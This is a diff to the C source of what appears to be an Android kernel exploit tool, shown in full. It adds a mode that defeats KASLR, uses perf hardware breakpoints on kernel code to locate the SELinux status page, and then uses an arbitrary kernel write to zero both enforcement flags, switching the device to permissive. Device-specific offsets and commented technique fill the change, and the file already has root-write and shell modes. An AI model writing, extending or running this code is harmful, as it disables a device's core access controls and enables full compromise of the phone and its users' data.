@@ -9,6 +9,7 @@
 #include "offsets.h"
 #include <sys/ioctl.h>
 #include <sys/mman.h>
+#include <linux/hw_breakpoint.h>
 #include <linux/perf_event.h>
 #include <sys/socket.h>
 #include <netinet/in.h>
@@ -1013,7 +1014,7 @@ static int run_stack_selinux(void) {
   pr_info("enforce before: %s\n", before);
 
   if (env_flag("OWNER_SELF", 1)) use_self_owner();
-  do_stack_write(text_addr(SELINUX_ENFORCING_OFF));
+  do_stack_write(kaslr_base + SELINUX_ENFORCING_OFF);
   usleep(100000);
 
   char after[8] = {0};
@@ -1506,6 +1507,281 @@ static int run_shell(void) {
   return 0;
 }
 
+/* ---- SELinux status page ---------------------------------------------- */
+
+/* libselinux's fast path (selinux_status_open) mmaps /sys/fs/selinux/status
+ * once and then answers selinux_status_getenforce() from that page instead of
+ * doing the getenforce syscall.  Flipping selinux_state.enforcing behind
+ * SELinux's back leaves the page saying 1, so adbd, system_server, installd and
+ * anything else on the fast path keep behaving as if the kernel were enforcing
+ * while /sys/fs/selinux/enforce reports 0.  Both have to be zeroed.
+ *
+ * The page is a single page from alloc_page() and has no symbol, so there is
+ * no offset to add: it is only reachable through selinux_state.ss->status_page.
+ * Two perf execution breakpoints get it back, and with it the pfn the kernel
+ * itself derives, which is the only trustworthy way to the page's bytes:
+ *
+ *   selinux_kernel_status_page+0x24  cbnz x20,...          x20 = ss->status_page
+ *   sel_mmap_handle_status+0x68      bl   remap_pfn_range  x2  = page_to_pfn()
+ *
+ * Both run on every open()/mmap() of /sys/fs/selinux/status, and the trap is
+ * taken before the instruction, so the registers already hold the loaded
+ * values.  Kernel breakpoints are per-CPU, hence the pin to CORE.
+ *
+ * The linear alias is then __phys_to_virt(pfn << 12), which on arm64 is
+ * (phys - memstart_addr) | PAGE_OFFSET.  memstart_addr is *not* the start of
+ * RAM on this device (it comes back as 0xffffffd480000000, i.e. -174 GiB, so
+ * the linear map sits 174 GiB above PAGE_OFFSET); it falls out of the two
+ * measured values instead of being assumed:
+ *
+ *   vmemmap  = status_page - pfn * sizeof(struct page)
+ *   memstart = ((VMEMMAP_START - vmemmap) / sizeof(struct page)) << 12
+ *
+ * Offsets below are measured on 03.00.06 / S3290 against
+ * work/ks-S3290-runtime.txt; the published table's .text offsets are shifted
+ * by +0x2bc8, so they are literals rather than active_offsets members. */
+#define S3290_KSTATUS_TEST_OFF 0x436564ULL /* cbnz x20 in status_page() */
+#define S3290_MMAP_PFN_OFF 0x4239c8ULL     /* bl remap_pfn_range in mmap() */
+#define KSTATUS_ENFORCING_OFF 0x8          /* u32 enforcing, u32 policyload */
+
+struct perf_bp {
+  int fd;
+  void *rb;
+  size_t len;
+};
+
+static int bp_open(struct perf_bp *e, uintptr_t addr, uint64_t mask) {
+  struct perf_event_attr a;
+  memset(&a, 0, sizeof a);
+  a.type = PERF_TYPE_BREAKPOINT;
+  a.size = sizeof a;
+  a.bp_type = HW_BREAKPOINT_X;
+  a.bp_addr = addr;
+  a.bp_len = HW_BREAKPOINT_LEN_4;
+  a.sample_period = 1;
+  a.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
+  a.sample_regs_intr = mask;
+  a.exclude_user = 1;
+  a.exclude_hv = 1;
+  a.disabled = 1;
+  a.wakeup_events = 1;
+
+  e->fd = (int)syscall(__NR_perf_event_open, &a, -1, CORE, -1, 0);
+  if (e->fd < 0) return -1;
+  e->len = (size_t)sysconf(_SC_PAGESIZE) * 9;
+  e->rb = mmap(NULL, e->len, PROT_READ | PROT_WRITE, MAP_SHARED, e->fd, 0);
+  if (e->rb == MAP_FAILED) {
+    e->rb = NULL;
+    close(e->fd);
+    e->fd = -1;
+    return -1;
+  }
+  return 0;
+}
+
+static void bp_close(struct perf_bp *e) {
+  if (e->rb) munmap(e->rb, e->len);
+  if (e->fd >= 0) close(e->fd);
+}
+
+/* Last sample's value for the single register in the mask.  The sample layout
+ * after the header is ip, abi, then one u64 per set bit of sample_regs_intr. */
+static int bp_read1(struct perf_bp *e, uint64_t *val, uintptr_t *ip_out) {
+  size_t pg = (size_t)sysconf(_SC_PAGESIZE);
+  struct perf_event_mmap_page *meta = e->rb;
+  uint64_t head = meta->data_head;
+  __sync_synchronize();
+  uint64_t tail = meta->data_tail;
+  unsigned char *data = (unsigned char *)e->rb + pg;
+  size_t size = pg * 8;
+  int n = 0;
+  while (tail < head) {
+    size_t off = (size_t)(tail % size);
+    struct perf_event_header h;
+    memcpy(&h, data + off, sizeof h);
+    if (h.size == 0 || h.size > size) break;
+    if (h.type == PERF_RECORD_SAMPLE) {
+      unsigned char *p = data + off + sizeof h;
+      uint64_t ip = 0, abi = 0, v = 0;
+      memcpy(&ip, p, 8);
+      memcpy(&abi, p + 8, 8);
+      memcpy(&v, p + 16, 8);
+      if (abi == 2) { /* PERF_SAMPLE_REGS_ABI_64 */
+        *val = v;
+        if (ip_out) *ip_out = (uintptr_t)ip;
+        n++;
+      }
+    }
+    tail += h.size;
+  }
+  meta->data_tail = tail;
+  return n;
+}
+
+/* Trigger both breakpoints with one open()+mmap() of the status file. */
+static int status_page_probe(uintptr_t *page_out, uint64_t *pfn_out) {
+  struct perf_bp a, b;
+  memset(&a, 0, sizeof a);
+  memset(&b, 0, sizeof b);
+  a.fd = b.fd = -1;
+
+  if (bp_open(&a, kaslr_base + S3290_KSTATUS_TEST_OFF, 1ULL << 20) != 0) {
+    pr_error("status: perf status_page: %s\n", strerror(errno));
+    return -1;
+  }
+  if (bp_open(&b, kaslr_base + S3290_MMAP_PFN_OFF, 1ULL << 2) != 0) {
+    pr_error("status: perf pfn: %s\n", strerror(errno));
+    bp_close(&a);
+    return -1;
+  }
+
+  ioctl(a.fd, PERF_EVENT_IOC_RESET, 0);
+  ioctl(b.fd, PERF_EVENT_IOC_RESET, 0);
+  ioctl(a.fd, PERF_EVENT_IOC_ENABLE, 0);
+  ioctl(b.fd, PERF_EVENT_IOC_ENABLE, 0);
+
+  int sfd = open("/sys/fs/selinux/status", O_RDONLY);
+  void *m = MAP_FAILED;
+  if (sfd >= 0) m = mmap(NULL, 4096, PROT_READ, MAP_SHARED, sfd, 0);
+
+  ioctl(a.fd, PERF_EVENT_IOC_DISABLE, 0);
+  ioctl(b.fd, PERF_EVENT_IOC_DISABLE, 0);
+  if (m != MAP_FAILED) munmap(m, 4096);
+  if (sfd >= 0) close(sfd);
+
+  uint64_t page = 0, pfn = 0;
+  uintptr_t ip1 = 0, ip2 = 0;
+  int n1 = bp_read1(&a, &page, &ip1);
+  int n2 = bp_read1(&b, &pfn, &ip2);
+  bp_close(&a);
+  bp_close(&b);
+  pr_info("status: samples page=%d pfn=%d (ip %#zx / %#zx)\n", n1, n2,
+          (size_t)ip1, (size_t)ip2);
+  if (!n1 || !n2) return -1;
+  *page_out = (uintptr_t)page;
+  *pfn_out = pfn;
+  return 0;
+}
+
+/* Zero status_page->enforcing (u32 at +8) and selinux_state.enforcing, then
+ * check that the mmapped page and the enforce attribute agree. */
+static int run_status_page(void) {
+  int sfd = open("/sys/fs/selinux/status", O_RDONLY);
+  if (sfd < 0) {
+    pr_error("status: open: %s\n", strerror(errno));
+    return 1;
+  }
+  void *map = mmap(NULL, 4096, PROT_READ, MAP_SHARED, sfd, 0);
+  if (map == MAP_FAILED) {
+    pr_error("status: mmap: %s\n", strerror(errno));
+    close(sfd);
+    return 1;
+  }
+  volatile uint32_t *st = map;
+  pr_info("status page: version=%u seq=%u enforcing=%u policyload=%u "
+          "deny_unknown=%u\n",
+          st[0], st[1], st[2], st[3], st[4]);
+
+  disable_rseq_for_thread();
+  set_unbuffer();
+  set_limit();
+  if (!active_offsets && select_offsets() < 0) return 1;
+  set_image_delta();
+  init_p0_profile();
+  init_ashmem_path();
+  pin_to_core(CORE);
+
+  /* kallsyms is unreadable here (kptr_restrict=2), so fit the slide the same
+   * way --fit does, or take it from the environment. */
+  uintptr_t slide = 0;
+  const char *ksl = getenv("KASLR_SLIDE");
+  if (ksl && *ksl) slide = (uintptr_t)strtoull(ksl, NULL, 0);
+  for (int i = 0; i < 3 && !slide; i++) slide = fit_slide_self();
+  if (!slide) {
+    pr_error("status: cannot fit the KASLR slide\n");
+    return 1;
+  }
+  kaslr_base = KIMAGE_TEXT_BASE + slide;
+  kaslr_slide = slide;
+  kaslr_done = 1;
+  pr_info("kaslr_base = %#zx (slide %#zx)\n", (size_t)kaslr_base,
+          (size_t)kaslr_slide);
+
+  uintptr_t page = 0;
+  uint64_t pfn = 0;
+  if (status_page_probe(&page, &pfn) != 0) {
+    pr_error("status: cannot read status_page / pfn\n");
+    return 1;
+  }
+
+  uintptr_t vmemmap = page - (uintptr_t)pfn * STRUCT_PAGE_SIZE;
+  int64_t pages = (int64_t)(VMEMMAP_START - vmemmap) / (int64_t)STRUCT_PAGE_SIZE;
+  uintptr_t memstart = (uintptr_t)(pages * (int64_t)PAGE_SIZE);
+  uintptr_t phys = (uintptr_t)pfn << PAGE_SHIFT;
+  uintptr_t direct = (phys - memstart) | P0_PAGE_OFFSET;
+  uintptr_t target = direct + KSTATUS_ENFORCING_OFF;
+
+  pr_info("status: page=%#zx pfn=%#llx vmemmap=%#zx memstart=%#zx\n",
+          (size_t)page, (unsigned long long)pfn, (size_t)vmemmap,
+          (size_t)memstart);
+  pr_info("status: phys=%#zx direct=%#zx target=%#zx\n", (size_t)phys,
+          (size_t)direct, (size_t)target);
+
+  /* Gates: refuse to write unless every measured value lands where it must.
+   * 12 GiB of RAM is 0x300000 pages; anything above 16 GiB is a bad read. */
+  if (pfn == 0 || pfn > 0x400000ULL) {
+    pr_error("status: pfn %#llx out of range, not writing\n",
+             (unsigned long long)pfn);
+    return 1;
+  }
+  if (!(direct & (1ULL << (39 - 1)))) {
+    pr_error("status: %#zx is not a linear address, not writing\n",
+             (size_t)direct);
+    return 1;
+  }
+
+  if (env_flag("OWNER_SELF", 1)) use_self_owner();
+
+  /* selinux_state.enforcing first.  While the page still says 1 the fast path
+   * behaves exactly as it does now, so this order never makes anything more
+   * enforcing than it already was. */
+  char e[8] = {0};
+  int efd = open("/sys/fs/selinux/enforce", O_RDONLY);
+  if (efd >= 0) {
+    (void)!read(efd, e, sizeof e - 1);
+    close(efd);
+  }
+  if (e[0] != '0') {
+    pr_info("write 1/2: selinux_state.enforcing <- 0 (was %s)\n", e);
+    do_stack_write(kaslr_base + SELINUX_ENFORCING_OFF);
+    usleep(100000);
+  } else {
+    pr_info("write 1/2: selinux_state.enforcing already 0\n");
+  }
+
+  pr_info("write 2/2: status_page->enforcing <- 0\n");
+  setenv("STACK_ZERO_WRITE", "1", 1);
+  do_stack_write(target);
+  unsetenv("STACK_ZERO_WRITE");
+  usleep(100000);
+
+  pr_info("after: version=%u seq=%u enforcing=%u policyload=%u deny_unknown=%u\n",
+          st[0], st[1], st[2], st[3], st[4]);
+  char e2[8] = {0};
+  efd = open("/sys/fs/selinux/enforce", O_RDONLY);
+  if (efd >= 0) {
+    (void)!read(efd, e2, sizeof e2 - 1);
+    close(efd);
+  }
+  pr_info("enforce attribute: %s\n", e2);
+  if (st[2] == 0 && e2[0] == '0') {
+    pr_success("status page and selinux_state agree: permissive\n");
+    return 0;
+  }
+  pr_error("status page still reports enforcing=%u\n", st[2]);
+  return 1;
+}
+
 int main(int argc, char **argv) {
     handle_umh_mode(argc, argv);
     if (argc == 1 || (argc > 1 && strcmp(argv[1], "--shell") == 0))
@@ -1530,6 +1806,8 @@ int main(int argc, char **argv) {
         return run_stack_probe();
     if (argc > 1 && strcmp(argv[1], "--selinux-write") == 0)
         return run_stack_selinux();
+    if (argc > 1 && strcmp(argv[1], "--status-page") == 0)
+        return run_status_page();
     if (argc > 1 && strcmp(argv[1], "--kstack-dump") == 0)
         return run_kstack_dump();
     if (argc > 1 && strcmp(argv[1], "--root-write") == 0)
